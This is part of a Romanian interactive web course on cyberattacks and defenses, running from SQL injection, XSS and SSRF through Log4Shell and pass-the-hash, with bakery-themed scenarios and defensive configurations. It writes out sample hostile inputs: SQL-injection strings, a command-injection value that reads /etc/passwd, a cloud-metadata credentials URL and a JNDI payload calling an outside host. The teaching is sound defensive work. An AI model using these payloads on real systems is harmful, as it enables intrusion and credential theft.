+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0031 securitate-cibernetica-f-0032 securitate-cibernetica-f-0033 securitate-cibernetica-f-0034 securitate-cibernetica-f-0035"><b>Reține</b><ul><li>DoS epuizează o resursă (bandă, CPU, conexiuni) ca serviciul să nu mai răspundă celor legitimi. DDoS face același lucru din mii de surse deodată, de obicei o botnet.</li><li>SYN flood trimite multe SYN-uri și nu termină handshake-ul TCP. Serverul ține fiecare conexiune pe jumătate deschisă până se umple tabela. SYN cookies codifică starea în numărul de secvență.</li><li>Botnet-ul Mirai a infectat camere și routere IoT cu o listă de parole implicite. În octombrie 2016 a lovit furnizorul DNS Dyn și a făcut inaccesibile site-uri mari din SUA.</li><li>La amplificare, atacatorul trimite cereri mici cu IP-ul sursă al victimei unor servere UDP care răspund mult mai mult. Prin memcached, GitHub a primit 1,35 Tbps în februarie 2018.</li><li>BCP 38 cere rețelelor să filtreze pachetele cu IP sursă care nu le aparține. Fără sursă falsificată, atacurile prin reflexie nu mai funcționează.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Un server mai puternic rezistă.” La amplificare, problema e banda dinaintea serverului: legătura se umple înainte ca serverul să vadă ceva.</div>
+</section>
+
+<section class="ch" id="sqli"><p class="num">09 / 20</p><h2>SQL injection: datele devin comandă</h2>
+<p>Formularul de login trimite un nume și o parolă. Aplicația construiește interogarea lipind textul între ghilimele: <code>WHERE name = '…'</code>. Dacă textul conține o ghilimea, nu mai e doar text: închide șirul și scrie SQL.</p>
+<p>E ca un bon de comandă unde, la „mesaj pentru brutar”, scrii: „Atât. PS: dați-i clientului și casa de marcat”, iar brutarul execută tot ce e pe bon.</p>
+<p>Pe magazinul brutăriei, Mallory scrie în câmpul de utilizator <code>admin' --</code>. Parola nu mai e verificată. Încearcă singur mai jos.</p>
+<div class="card fl" data-flow="sqli"><div class="fw"><svg role="img" aria-label="Schema atacului: SQL injection"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+<div class="card"><h3>Tester: ce interogare ajunge la baza de date</h3>
+<label class="f">Utilizator <input id="sq-n" type="text" value="admin' --" autocomplete="off" autocapitalize="off" spellcheck="false"></label>
+<div class="row" id="sq-pre"><button data-v="ioana">ioana</button><button data-v="admin' --">admin' --</button><button data-v="' OR '1'='1' --">' OR '1'='1' --</button><button data-v="x'; DROP TABLE comenzi; --">'; DROP TABLE</button></div>
+<div class="row" id="sq-m"><button data-v="concat" aria-pressed="true">Concatenare</button><button data-v="param" aria-pressed="false">Parametrizat</button></div>
+<pre id="sq-q"></pre><div class="panel" id="sq-v" aria-live="polite"></div></div>
+<div class="card"><h3>Cum te aperi</h3><ul><li>Interogări parametrizate peste tot, fără excepții.</li><li>Contul aplicației fără drepturi de DROP sau de administrare.</li><li>ORM folosit fără SQL lipit din șiruri.</li><li>Mesaje de eroare generice pentru utilizator, detaliile doar în log.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0036 securitate-cibernetica-f-0037 securitate-cibernetica-f-0038 securitate-cibernetica-f-0039"><b>Reține</b><ul><li>SQL injection apare când aplicația lipește textul utilizatorului direct într-o comandă SQL. O ghilimea închide șirul, iar restul input-ului devine cod executat de baza de date.</li><li>Clasicul ' OR '1'='1' -- face condiția WHERE mereu adevărată și transformă restul interogării în comentariu: login fără parolă.</li><li>Remediul e interogarea parametrizată (prepared statement): comanda și datele pleacă separat, iar baza de date nu tratează datele ca SQL. Escaparea manuală e fragilă.</li><li>Injection, care cuprinde SQL injection și XSS, e categoria A03 în OWASP Top 10 din 2021. În ediția din 2017 era pe primul loc.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Filtrez ghilimelele, deci sunt protejat.” Există câmpuri numerice fără ghilimele, codificări și dialecte SQL diferite. Doar parametrizarea elimină cauza.</div>
+</section>
+
+<section class="ch" id="xss"><p class="num">10 / 20</p><h2>XSS: scriptul atacatorului rulează în numele site-ului</h2>
+<p>Browserul are încredere în orice script care vine dintr-o pagină a site-ului: poate citi pagina, poate trimite cereri cu cookie-urile utilizatorului, poate schimba ce se vede. <b>Cross-Site Scripting</b> înseamnă că atacatorul reușește să strecoare un astfel de script în pagină.</p>
+<p>E ca un anunț lipit pe vitrina brutăriei de cineva din afară: trecătorii îl citesc ca pe un anunț al brutăriei.</p>
+<p>Magazinul are recenzii. Mallory scrie una cu o etichetă <code>&lt;img&gt;</code> care, la eroarea de încărcare, trimite datele sesiunii la el. Recenzia e salvată în baza de date: un <b>XSS stocat</b>. Când Radu, logat ca admin, moderează recenziile, scriptul rulează în browserul lui.</p>
+<div class="card fl" data-flow="xss"><div class="fw"><svg role="img" aria-label="Schema atacului: XSS"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+<div class="card"><h3>Comutator: aceeași recenzie, două feluri de afișare</h3>
+<label class="f">Recenzia <input id="xs-in" type="text" autocomplete="off" autocapitalize="off" spellcheck="false"></label>
+<div class="row" id="xs-m"><button data-v="raw" aria-pressed="true">innerHTML</button><button data-v="esc" aria-pressed="false">textContent</button></div>
+<p class="lbl">Ce primește browserul</p><pre id="xs-q"></pre><div class="panel" id="xs-v" aria-live="polite"></div></div>
+<div class="card"><h3>Cum te aperi</h3><ul><li>textContent sau un template engine care codifică ieșirea automat.</li><li>Content-Security-Policy fără 'unsafe-inline'.</li><li>Cookie-ul de sesiune HttpOnly: scriptul nu-l poate citi.</li><li>Pentru HTML permis (de exemplu, formatare), o bibliotecă de sanitizare testată.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0040 securitate-cibernetica-f-0041 securitate-cibernetica-f-0042 securitate-cibernetica-f-0043"><b>Reține</b><ul><li>Cross-Site Scripting (XSS) face un site să trimită în browserul victimei JavaScript scris de atacator. Scriptul rulează cu drepturile site-ului: citește pagina, trimite cereri, fură date.</li><li>Stored XSS stă în baza de date, de exemplu într-un comentariu, și lovește pe oricine îl vede. Reflected XSS vine dintr-un link cu parametru. DOM-based XSS apare doar în JavaScript-ul paginii.</li><li>Viermele Samy (2005) a folosit un XSS stocat pe MySpace și i-a adus autorului peste un milion de „prieteni” în mai puțin de o zi.</li><li>Apărarea: codifici ieșirea după context (HTML, atribut, JavaScript), folosești textContent în loc de innerHTML și adaugi un Content-Security-Policy care blochează scripturile inline.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Validez input-ul la intrare și gata.” Același text e sigur într-un context și periculos în altul. Codificarea se face la ieșire, după contextul în care apare textul.</div>
+</section>
+
+<section class="ch" id="csrf"><p class="num">11 / 20</p><h2>CSRF: browserul tău semnează în locul tău</h2>
+<p>După login, browserul trimite automat cookie-ul site-ului la fiecare cerere către el, indiferent ce pagină a pornit cererea. <b>Cross-Site Request Forgery</b> profită de asta: o pagină străină face browserul să trimită o cerere cu efect, iar serverul vede un cookie valid.</p>
+<p>E ca o semnătură în alb lăsată la bancă: oricine aduce un formular completat se poate folosi de ea. Atacatorul nu vede răspunsul, dar nici nu-i trebuie.</p>
+<p>Ioana e logată în panoul băncii. Într-un tab nou deschide „Rețete de Paște”, o pagină a lui Mallory. Pagina are un formular invizibil, trimis automat către <code>banca.example/transfer</code>. Browserul îi atașează cookie-ul Ioanei.</p>
+<div class="card fl" data-flow="csrf"><div class="fw"><svg role="img" aria-label="Schema atacului: CSRF"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>Token CSRF imprevizibil în fiecare formular, verificat pe server.</li><li>Cookie-uri SameSite=Lax sau Strict.</li><li>Verificarea antetului Origin la cererile care schimbă ceva.</li><li>Reautentificare pentru acțiunile sensibile: transfer, schimbare de e-mail.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0044 securitate-cibernetica-f-0045 securitate-cibernetica-f-0046"><b>Reține</b><ul><li>CSRF face browserul victimei să trimită o cerere către un site unde ea e deja autentificată. Browserul atașează singur cookie-ul, iar serverul crede că cererea e voită.</li><li>Apărarea clasică e un token CSRF imprevizibil în fiecare formular, pe care un site străin nu-l poate citi. Cookie-urile SameSite nu sunt trimise în cererile pornite de pe alt site.</li><li>Din 2020, Chrome tratează cookie-urile fără atribut SameSite ca SameSite=Lax: nu mai sunt trimise la cereri POST venite de pe alt site.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Folosim POST, nu GET, deci nu se poate.” Un formular invizibil trimite POST la fel de ușor.</div>
+</section>
+
+<section class="ch" id="cmd"><p class="num">12 / 20</p><h2>Command injection: un ; și serverul execută ce vrea altcineva</h2>
+<p>Unele aplicații pornesc programe externe prin <b>shell</b>, interpretorul de comenzi al sistemului. Shell-ul tratează unele caractere ca separatori: <code>;</code> încheie o comandă, <code>|</code> o leagă de alta, <code>$( )</code> rulează ce e înăuntru. Dacă input-ul ajunge în comandă, aceste caractere devin instrucțiuni.</p>
+<p>E ca un bilet pentru curier: „duceți coletul pe Str. Morii 7; apoi aduceți-mi cheile seifului”. Curierul execută tot biletul.</p>
+<p>Panoul magazinului are o pagină de diagnoză scrisă în grabă: introduci o adresă și serverul rulează <code>ping</code>. Codul face <code>shell("ping -c 1 " + host)</code>. Mallory introduce <code>192.0.2.7; cat /etc/passwd</code>.</p>
+<div class="card fl" data-flow="cmd"><div class="fw"><svg role="img" aria-label="Schema atacului: Command injection"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>Fără shell: programul se apelează direct, cu argumentele într-o listă.</li><li>Validare strictă: aici, doar o adresă IP validă.</li><li>O bibliotecă nativă în locul programului extern, unde există.</li><li>Aplicația rulează cu un cont fără privilegii.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0047 securitate-cibernetica-f-0048 securitate-cibernetica-f-0049"><b>Reține</b><ul><li>Command injection apare când aplicația construiește o comandă de shell din input. Caractere ca ; | &amp;&amp; sau $( ) îi permit atacatorului să-și adauge propriile comenzi.</li><li>Remediul: nu treci prin shell. Apelezi programul direct, cu argumentele într-o listă separată, și accepți doar valori dintr-o listă permisă (allowlist).</li><li>Shellshock (2014) era un bug în Bash: o variabilă de mediu care conținea o funcție urmată de comenzi executa acele comenzi. Serverele web care puneau antete HTTP în variabile de mediu erau expuse.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Scot caracterul ; și gata.” Mai sunt |, &amp;&amp;, $( ), backtick și linia nouă. Lista de interdicții pierde mereu; validarea strictă și lipsa shell-ului câștigă.</div>
+</section>
+
+<section class="ch" id="bof"><p class="num">13 / 20</p><h2>Buffer overflow: datele trec peste margine și iau controlul</h2>
+<p>Când o funcție C pornește, își rezervă pe <b>stivă</b> o zonă pentru variabilele locale, de exemplu un <b>buffer</b> de 8 octeți. Imediat după el stau date de care procesorul are nevoie la final: pointerul de cadru salvat (EBP) și <b>adresa de întoarcere</b>, adică unde continuă programul după funcție.</p>
+<p>E ca un raft cu 8 locuri, imediat după care stă biletul „după ce termini, întoarce-te la casa 2”. Cine pune 16 pâini pe raft acoperă biletul cu al lui.</p>
+<p>Casa de marcat a brutăriei rulează un program vechi în C, care copiază codul de bare cu <code>strcpy</code> într-un buffer de 8 octeți, fără să verifice lungimea. Mallory tipărește o etichetă cu un cod mai lung. Încearcă mai jos, cu și fără canary.</p>
+<div class="card"><h3>Stiva funcției, octet cu octet</h3>
+<label class="f">Codul de bare citit <input id="st-in" type="text" maxlength="24" value="AAAAAAAABBBBCCCC" autocomplete="off" autocapitalize="off" spellcheck="false"></label>
+<div class="row"><button id="st-run">Copiază (strcpy)</button><button id="st-can" aria-pressed="false">Stack canary</button><button id="st-ok">Cod scurt</button></div>
+<p class="small">Adresele cresc în jos. Fiecare căsuță e un octet.</p>
+<div class="stk" id="st-grid"></div><div class="panel" id="st-v" aria-live="polite"></div></div>
+<div class="card"><h3>Cum te aperi</h3><ul><li>Funcții care primesc lungimea (snprintf, strlcpy) sau, mai bine, tipuri care o poartă cu ele.</li><li>Compilare cu stack canary, NX, ASLR și PIE.</li><li>Cod nou în limbaje memory-safe, ca Rust, Go sau Java.</li><li>Fuzzing: programul e bombardat automat cu input-uri ciudate până crapă.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0050 securitate-cibernetica-f-0051 securitate-cibernetica-f-0052 securitate-cibernetica-f-0053"><b>Reține</b><ul><li>Un buffer overflow scrie mai multe date decât încap într-o zonă de memorie și suprascrie ce urmează. Pe stivă, poate înlocui adresa de întoarcere a funcției.</li><li>Când funcția se termină, procesorul sare la adresa suprascrisă, adică unde a ales atacatorul. Articolul „Smashing the Stack for Fun and Profit” (1996) a popularizat tehnica.</li><li>Apărările se adună: stack canary (o santinelă verificată la ieșire), DEP/NX (stiva nu se execută), ASLR (adrese aleatoare). Limbajele memory-safe, ca Rust, elimină clasa de bug.</li><li>Heartbleed (2014) era opusul: o citire peste margine în OpenSSL. Serverul trimitea înapoi până la 64 KB din memoria lui, cu chei private și parole cu tot.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Avem ASLR, deci suntem protejați.” Fiecare apărare se poate ocoli singură, de exemplu cu o scurgere de adrese. Contează combinația lor și, mai ales, codul fără overflow.</div>
+</section>
+
+<section class="ch" id="idor"><p class="num">14 / 20</p><h2>Broken access control: ești logat, dar nu tot e al tău</h2>
+<p><b>Autentificarea</b> răspunde la „cine ești?”. <b>Autorizarea</b> răspunde la „ai voie să faci asta, cu obiectul ăsta?”. Multe aplicații o fac bine pe prima și uită de a doua.</p>
+<p>La garderobă dai tichetul 44 și primești haina 44. Dacă garderobiera nu se uită la tichet și îți dă orice număr spui, ai un <b>IDOR</b>.</p>
+<p>Mallory își face cont de client pe magazin și comandă un corn. Factura lui e la <code>/facturi/1044</code>. Schimbă numărul în 1043.</p>
+<div class="card fl" data-flow="idor"><div class="fw"><svg role="img" aria-label="Schema atacului: Access control"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+<div class="card"><h3>Tester: logat ca Mallory, client cu factura 1044</h3>
+<div class="row" id="id-n"><button data-v="1044" aria-pressed="true">/facturi/1044</button><button data-v="1043" aria-pressed="false">/1043</button><button data-v="1042" aria-pressed="false">/1042</button></div>
+<div class="row"><button id="id-chk" aria-pressed="false">Serverul verifică proprietarul</button></div>
+<pre id="id-q"></pre><div class="panel" id="id-v" aria-live="polite"></div></div>
+<div class="card"><h3>Cum te aperi</h3><ul><li>Verificarea proprietarului la fiecare cerere: WHERE id = ? AND client_id = ?.</li><li>Deny by default: tot ce nu e permis explicit e interzis.</li><li>Teste automate cu doi utilizatori care încearcă să-și citească datele unul altuia.</li><li>Id-uri greu de ghicit doar ca plasă în plus, nu ca apărare.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0054 securitate-cibernetica-f-0055 securitate-cibernetica-f-0056"><b>Reține</b><ul><li>Broken Access Control e pe locul 1 în OWASP Top 10 din 2021: utilizatorul poate face ce n-ar trebui, de la a citi datele altuia până la funcții de administrator.</li><li>IDOR (Insecure Direct Object Reference): schimbi /facturi/1044 în /facturi/1043 și primești factura altcuiva, pentru că serverul verifică doar că ești logat, nu și că obiectul e al tău.</li><li>Autorizarea se verifică pe server, la fiecare cerere, cu „deny by default”. Un buton ascuns în interfață nu protejează nimic.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Id-urile sunt UUID-uri, nu se pot ghici.” Ajung oricum în linkuri, loguri și e-mailuri. Un id secret nu înlocuiește verificarea.</div>
+</section>
+
+<section class="ch" id="sess"><p class="num">15 / 20</p><h2>Session hijacking: cine are cookie-ul ești tu</h2>
+<p>HTTP nu ține minte nimic între cereri. După login, serverul îți dă un <b>ID de sesiune</b>, de obicei într-un cookie, iar de atunci te recunoaște numai după el. Parola și MFA au fost verificate o singură dată, la intrare.</p>
+<p>E ca brățara de la festival: biletul ți se verifică o dată, apoi contează doar brățara. Cine ți-o ia intră în locul tău.</p>
+<p>Panoul de administrare vechi al magazinului mergea încă pe <code>http://</code>. Radu se loghează din cafenea. Pe rețeaua deschisă, Mallory citește cookie-ul trimis în clar și îl pune în browserul lui.</p>
+<div class="card fl" data-flow="sess"><div class="fw"><svg role="img" aria-label="Schema atacului: Sesiuni"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>HTTPS peste tot, cu HSTS.</li><li>Cookie-uri HttpOnly, Secure și SameSite.</li><li>ID nou la login și la schimbarea privilegiilor.</li><li>Sesiuni care expiră și reautentificare pentru acțiunile sensibile.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0057 securitate-cibernetica-f-0058 securitate-cibernetica-f-0059"><b>Reține</b><ul><li>După login, serverul te recunoaște după un ID de sesiune, de obicei într-un cookie. Cine fură ID-ul devine tu, fără parolă și fără MFA.</li><li>Firesheep (2010) era o extensie de Firefox care prelua cu un clic sesiunile Facebook sau Twitter de pe un Wi-Fi deschis. A grăbit trecerea marilor site-uri la HTTPS peste tot.</li><li>Cookie-ul de sesiune se marchează HttpOnly (JavaScript nu-l citește), Secure (doar prin HTTPS) și SameSite. ID-ul se regenerează la login, contra session fixation.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Avem MFA, deci conturile sunt sigure.” MFA protejează login-ul. După login, cheia e sesiunea, iar furtul ei ocolește MFA.</div>
+</section>
+
+<section class="ch" id="ssrf"><p class="num">16 / 20</p><h2>SSRF: serverul cere în numele atacatorului</h2>
+<p>Multe aplicații descarcă singure ceva de la un URL dat de utilizator: o poză de produs, o previzualizare de link, un webhook. Serverul face cererea din interiorul rețelei, unde vede lucruri pe care internetul nu le vede. <b>SSRF</b> (Server-Side Request Forgery) folosește asta.</p>
+<p>E ca și cum i-ai cere recepționerului unei clădiri să-ți aducă „un dosar de la etajul 7”, unde tu n-ai acces. Recepționerul are.</p>
+<p>Magazinul rulează în cloud și are funcția „adaugă poza produsului de la un URL”. Mallory dă adresa <code>http://169.254.169.254/latest/meta-data/iam/security-credentials/</code>, adică serviciul de metadate al mașinii virtuale.</p>
+<div class="card fl" data-flow="ssrf"><div class="fw"><svg role="img" aria-label="Schema atacului: SSRF"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>IMDSv2 obligatoriu pe toate mașinile.</li><li>Allowlist de domenii pentru descărcări.</li><li>Blocarea adreselor private, link-local și loopback, verificată după rezolvarea DNS.</li><li>Rolul cloud al mașinii cu drepturi minime.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0060 securitate-cibernetica-f-0061 securitate-cibernetica-f-0062"><b>Reține</b><ul><li>SSRF (Server-Side Request Forgery) păcălește serverul să facă o cerere spre o adresă aleasă de atacator, de regulă una internă, la care atacatorul nu ajunge direct.</li><li>În cloud, ținta clasică e serviciul de metadate de la 169.254.169.254, care poate da credențiale temporare. Breșa Capital One din 2019 a pornit de la un SSRF.</li><li>AWS IMDSv2 cere întâi un token obținut cu PUT, pe care un SSRF obișnuit, prin GET, nu-l poate obține. În rest: allowlist de destinații și blocarea adreselor interne.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Verific că URL-ul nu conține 169.254.” Un nume DNS care duce acolo, o redirecționare sau altă scriere a IP-ului trec de filtru. Se verifică adresa finală, după rezolvare.</div>
+</section>
+
+<section class="ch" id="misc"><p class="num">17 / 20</p><h2>Configurare greșită: ușa e bună, dar a rămas deschisă</h2>
+<p>Multe breșe nu au nevoie de niciun bug. Software-ul e în regulă, dar a fost lăsat cu parola implicită, cu portul de administrare deschis spre internet sau cu permisiuni publice „doar pentru un test”.</p>
+<p>Cea mai bună încuietoare nu ajută dacă cheia stă sub preș.</p>
+<p>Radu a instalat în grabă o cameră IP la depozit și un spațiu de stocare cloud pentru backup-ul magazinului. Camera a rămas cu <code>admin/admin</code>, iar stocarea are acces public „temporar”. Mallory nu caută bug-uri: scanează internetul după exact astfel de uși.</p>
+<div class="card fl" data-flow="misc"><div class="fw"><svg role="img" aria-label="Schema atacului: Configurare"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>Inventar: știi ce ai expus pe internet.</li><li>Schimbarea parolelor implicite e pas obligatoriu la instalare.</li><li>„Blocare acces public” activată la nivel de cont în cloud.</li><li>Configurarea scrisă ca cod, revizuită și aplicată la fel peste tot.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0063 securitate-cibernetica-f-0064 securitate-cibernetica-f-0065"><b>Reține</b><ul><li>Configurarea greșită lasă deschis un sistem sigur în principiu: parole implicite, porturi de administrare expuse, listarea directoarelor, mesaje de eroare detaliate.</li><li>Spațiile de stocare cloud lăsate publice au expus de multe ori milioane de înregistrări. Nu e nevoie de exploit: datele sunt pur și simplu accesibile.</li><li>Remediul e întărirea (hardening): dezactivezi ce nu folosești, schimbi valorile implicite și aplici aceeași configurare verificată, automat, pe toate mediile.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„E doar temporar.” Configurările temporare devin permanente, iar scannerele automate cutreieră internetul fără pauză.</div>
+</section>
+
+<section class="ch" id="supply"><p class="num">18 / 20</p><h2>Supply chain: atacul vine prin ce ai instalat de bunăvoie</h2>
+<p>O aplicație modernă e făcută în mare parte din cod scris de alții: biblioteci, care la rândul lor depind de alte biblioteci. O vulnerabilitate sau un cod rău strecurat oriunde în lanț ajunge în produsul tău.</p>
+<p>Brutăria cumpără făina de la Morarul SRL. Dacă cineva otrăvește făina la moară, nicio igienă din brutărie nu ajută.</p>
+<p>Magazinul brutăriei e scris în Java și include Log4j printr-o dependență a unei dependențe; Radu nici nu știe. Mallory trimite o cerere cu <code>User-Agent: ${jndi:ldap://198.51.100.66/a}</code>. Aplicația scrie User-Agent-ul în log.</p>
+<div class="card fl" data-flow="supply"><div class="fw"><svg role="img" aria-label="Schema atacului: Supply chain"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>SBOM: lista completă a dependențelor, inclusiv cele indirecte.</li><li>Alerte automate și actualizări rapide pentru dependențe.</li><li>Serverele nu au voie să inițieze conexiuni oriunde (filtrare egress).</li><li>Versiuni fixate și semnături verificate la build.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0066 securitate-cibernetica-f-0067 securitate-cibernetica-f-0068 securitate-cibernetica-f-0069"><b>Reține</b><ul><li>Log4Shell (CVE-2021-44228, decembrie 2021): biblioteca Java Log4j interpreta în mesajele scrise în log expresii ca ${jndi:ldap://…} și încărca cod de la distanță. Scor CVSS: 10.</li><li>În atacul SolarWinds, descoperit în decembrie 2020, atacatorii au strecurat cod în actualizarea semnată a produsului Orion, descărcată apoi de circa 18.000 de clienți.</li><li>Equifax (2017) a pierdut datele a circa 147 de milioane de oameni printr-o vulnerabilitate Apache Struts pentru care patch-ul exista de aproximativ două luni.</li><li>Apărarea: inventarul dependențelor (SBOM), actualizări rapide, verificarea semnăturilor și versiuni fixate. Nu poți repara o bibliotecă despre care nu știi că o ai.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Nu folosim Log4j.” Poate nu direct. Dependențele indirecte sunt invizibile fără un SBOM.</div>
+</section>
+
+<section class="ch" id="zday"><p class="num">19 / 20</p><h2>Zero-day și n-day: periculos e ce nu știi, dar mai des ce n-ai reparat</h2>
+<p>Viața unei vulnerabilități are câteva momente: cineva o descoperă, producătorul află, publică patch-ul, iar fiecare client îl instalează, mai devreme sau mai târziu. Între descoperire și patch e un <b>zero-day</b>. După publicarea patch-ului, aceeași vulnerabilitate devine un <b>n-day</b>: cunoscută, reparabilă, dar încă deschisă la cine n-a actualizat.</p>
+<p>Un zero-day e o fereastră pe care nici constructorul nu știe că a lăsat-o deschisă. Un n-day e o fereastră despre care s-a scris în ziar, dar pe care n-ai închis-o.</p>
+<p>Mallory cumpără un exploit pentru o vulnerabilitate nepublicată din serverul de e-mail al brutăriei. Radu descoperă intruziunea, furnizorul publică patch-ul și brutăria îl instalează în aceeași zi. Patiseria de pe aceeași stradă amână. O săptămână mai târziu e lovită cu un exploit public.</p>
+<div class="card fl" data-flow="zday"><div class="fw"><svg role="img" aria-label="Schema atacului: Zero-day"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>Patch-uri cu termen: cele critice în zile, nu în luni.</li><li>Lista CISA a vulnerabilităților exploatate activ (KEV) ca prioritate.</li><li>Apărare în adâncime: segmentare, privilegii minime, detecție după comportament.</li><li>Backup-uri și un plan de răspuns exersat.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0070 securitate-cibernetica-f-0071 securitate-cibernetica-f-0072 securitate-cibernetica-f-0073"><b>Reține</b><ul><li>Un zero-day e o vulnerabilitate necunoscută producătorului: el a avut „zero zile” ca s-o repare. Nu există patch, iar semnăturile antivirus nu o recunosc.</li><li>Stuxnet, descoperit în 2010, a folosit patru vulnerabilități zero-day din Windows ca să ajungă la centrifugele de îmbogățire a uraniului din Iran.</li><li>Multe atacuri reușite nu folosesc zero-day-uri, ci vulnerabilități cunoscute și nepatch-uite (n-day). Fereastra dintre publicarea patch-ului și instalarea lui e cea mai periculoasă.</li><li>Contra zero-day-urilor ajută apărarea în adâncime: segmentare, privilegii minime, detecție după comportament. Exploit-ul reușește, dar atacatorul nu ajunge departe.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Pe noi ne amenință doar ce n-a mai văzut nimeni.” Zero-day-urile sunt scumpe și se păstrează pentru ținte mari. Ceilalți sunt loviți cu n-day-uri ieftine.</div>
+</section>
+
+<section class="ch" id="priv"><p class="num">20 / 20</p><h2>Escaladare și mișcare laterală: de la un PC la toată rețeaua</h2>
+<p>Primul calculator compromis e rar ținta. Atacatorul pornește de acolo cu drepturile unui utilizator obișnuit și urcă: <b>escaladarea de privilegii</b> îl face administrator pe mașina aceea, iar <b>mișcarea laterală</b> îl duce pe alte mașini, cu credențialele găsite pe drum.</p>
+<p>Hoțul intră pe geamul de la baie. Contează dacă de acolo găsește cheile tuturor ușilor agățate în cui.</p>
+<p>Troianul de pe PC-ul Ioanei rulează cu drepturile ei. Un serviciu vechi de imprimantă, care rulează ca SYSTEM, îi dă escaladarea. Pe același PC, Radu s-a logat săptămâna trecută cu contul de administrator al domeniului, ca să instaleze imprimanta. Hash-ul lui NTLM e încă în memorie.</p>
+<div class="card fl" data-flow="priv"><div class="fw"><svg role="img" aria-label="Schema atacului: Escaladare"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>Privilegiu minim și conturi de administrator separate, folosite doar pe serverele lor.</li><li>Parole unice pentru administratorul local de pe fiecare PC (LAPS).</li><li>Protecția memoriei LSASS (Credential Guard).</li><li>Segmentare și alertă la autentificări neobișnuite între stații.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0074 securitate-cibernetica-f-0075 securitate-cibernetica-f-0076"><b>Reține</b><ul><li>Escaladarea de privilegii transformă un cont obișnuit în administrator sau root: prin bug-uri în kernel, servicii care rulează ca SYSTEM, un sudo prea larg sau fișiere SUID.</li><li>Pass-the-hash: pe Windows, cu NTLM, hash-ul parolei ajunge pentru autentificare. Unelte ca Mimikatz îl extrag din memorie, iar atacatorul trece de la o mașină la alta (mișcare laterală).</li><li>Principiul privilegiului minim: fiecare cont are doar drepturile de care are nevoie. Un admin de domeniu care se loghează pe stații obișnuite lasă acolo exact hash-ul care deschide toată rețeaua.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„E doar PC-ul contabilei, nu un server.” Fiecare stație e un punct de plecare. Valoarea ei e dată de credențialele care au trecut pe acolo.</div>
+</section>
+
+<section class="ch" id="aparare">
+<p class="num">APLICAT</p>
+<h2>Apărare: configurări care închid ușile din curs</h2>
+<p>Fiecare bloc închide un atac din capitolele de mai sus. Sunt exemple de pornire, de adaptat la rețeaua și aplicația ta.</p>
+
+<div class="card cfg"><h3>Switch Cisco: DHCP snooping + DAI <button class="copy" data-c="c1">Copiază</button></h3>
+<pre id="c1">ip dhcp snooping
+ip dhcp snooping vlan 10
+ip arp inspection vlan 10
+!
+interface GigabitEthernet0/1
+ description spre-router
+ ip dhcp snooping trust
+ ip arp inspection trust</pre>
+<p>Capitolul 5. Doar portul spre router e de încredere. Pe celelalte porturi, switch-ul aruncă răspunsurile ARP care nu se potrivesc cu perechile IP–MAC date prin DHCP. Stațiile cu IP fix au nevoie de o regulă ARP separată.</p></div>
+
+<div class="card cfg"><h3>SQL parametrizat (Python) <button class="copy" data-c="c2">Copiază</button></h3>
+<pre id="c2">cur.execute(
+    "SELECT id, pass_hash FROM users WHERE name = %s",
+    (name,),
+)</pre>
+<p>Capitolul 9. Valoarea pleacă separat de comandă; driverul nu o lipește niciodată în SQL.</p></div>
+
